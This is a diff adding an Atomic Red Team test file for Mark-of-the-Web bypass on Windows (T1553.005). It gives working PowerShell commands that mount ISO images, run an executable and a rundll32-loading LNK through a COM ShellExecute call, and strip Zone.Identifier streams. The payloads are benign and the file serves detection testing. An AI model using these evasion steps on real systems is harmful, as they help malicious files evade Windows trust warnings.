@@ -1,0 +1,90 @@
+technique_id: T1553.005
+name: 'Subvert Trust Controls: Mark-of-the-Web Bypass'
+platform: windows
+tests:
+- name: Mount ISO image
+  description: 'Mounts ISO image downloaded from internet to evade Mark-of-the-Web.
+    Upon successful execution, powershell will download the .iso from the native Red
+    Team repo, and mount the image. The provided sample ISO simply has a Reports shortcut
+    file in it. Reference: https://www.microsoft.com/security/blog/2021/05/27/new-sophisticated-email-based-attack-from-nobelium/'
+  command: 'Mount-DiskImage -ImagePath "#{path_of_iso}"
+
+    '
+  cleanup: 'Dismount-DiskImage -ImagePath "#{path_of_iso}" | Out-Null
+
+    '
+  input_arguments:
+    path_of_iso:
+      description: Path to ISO file
+      type: path
+      default: PathToAtomicsFolder\T1553.005\bin\T1553.005.iso
+- name: Mount an ISO image and run executable from the ISO
+  description: "Mounts an ISO image downloaded from internet to evade Mark-of-the-Web\
+    \ and run hello.exe executable from the ISO. \nUpon successful execution, powershell\
+    \ will download the .iso from the native Red Team repo, mount the image, and run\
+    \ the executable from the ISO image that will open command prompt echoing \"Hello,\
+    \ World!\". \nISO provided by:https://twitter.com/mattifestation/status/1398323532988399620\
+    \ Reference:https://www.microsoft.com/security/blog/2021/05/27/new-sophisticated-email-based-attack-from-nobelium/,"
+  command: 'Mount-DiskImage -ImagePath "#{path_of_iso}" -StorageType ISO -Access ReadOnly
+
+    $keep = Get-Volume -FileSystemLabel "TestIso"
+
+    $driveLetter = ($keep | Get-Volume).DriveLetter
+
+    invoke-item "$($driveLetter):\hello.exe"
+
+    '
+  cleanup: 'Dismount-DiskImage -ImagePath "#{path_of_iso}" | Out-Null
+
+    Stop-process -name "hello" -Force -ErrorAction ignore
+
+    '
+  input_arguments:
+    path_of_iso:
+      description: Path to ISO file
+      type: path
+      default: PathToAtomicsFolder\T1553.005\bin\FeelTheBurn.iso
+- name: Remove the Zone.Identifier alternate data stream
+  description: 'Remove the Zone.Identifier alternate data stream which identifies
+    the file as downloaded from the internet.
+
+    Removing this allows more freedom in executing scripts in PowerShell and avoids
+    opening files in protected view.'
+  command: 'Unblock-File -Path #{file_path}
+
+    '
+  cleanup: 'Set-Content -Path #{file_path} -Stream Zone.Identifier -Value ''[ZoneTransfer]'',''ZoneId=3''
+
+    '
+  input_arguments:
+    file_to_download:
+      description: File that will be downloaded to test against.
+      type: url
+      default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/README.md
+    file_path:
+      description: File to have the Zone.Identifier removed.
+      type: string
+      default: $env:tmp\ReadMe.md
+- name: Execute LNK file from ISO
+  description: Executes LNK file document.lnk from AllTheThings.iso. Link file executes
+    cmd.exe and rundll32 to in order to load and execute AllTheThingsx64.dll from
+    the ISO which spawns calc.exe.
+  command: 'Mount-DiskImage -ImagePath "#{path_of_iso}" -StorageType ISO -Access ReadOnly
+
+    $keep = Get-Volume -FileSystemLabel "AllTheThings"
+
+    $driveLetter = ($keep | Get-Volume).DriveLetter
+
+    $instance = [activator]::CreateInstance([type]::GetTypeFromCLSID("{c08afd90-f2a1-11d1-8455-00a0c91f3880}"))
+
+    $instance.Document.Application.ShellExecute($driveLetter+":\document.lnk","",$driveLetter+":\",$null,0)
+
+    '
+  cleanup: 'Dismount-DiskImage -ImagePath "#{path_of_iso}" | Out-Null
+
+    '
+  input_arguments:
+    path_of_iso:
+      description: Path to ISO file
+      type: path
+      default: PathToAtomicsFolder\T1553.005\bin\AllTheThings.iso
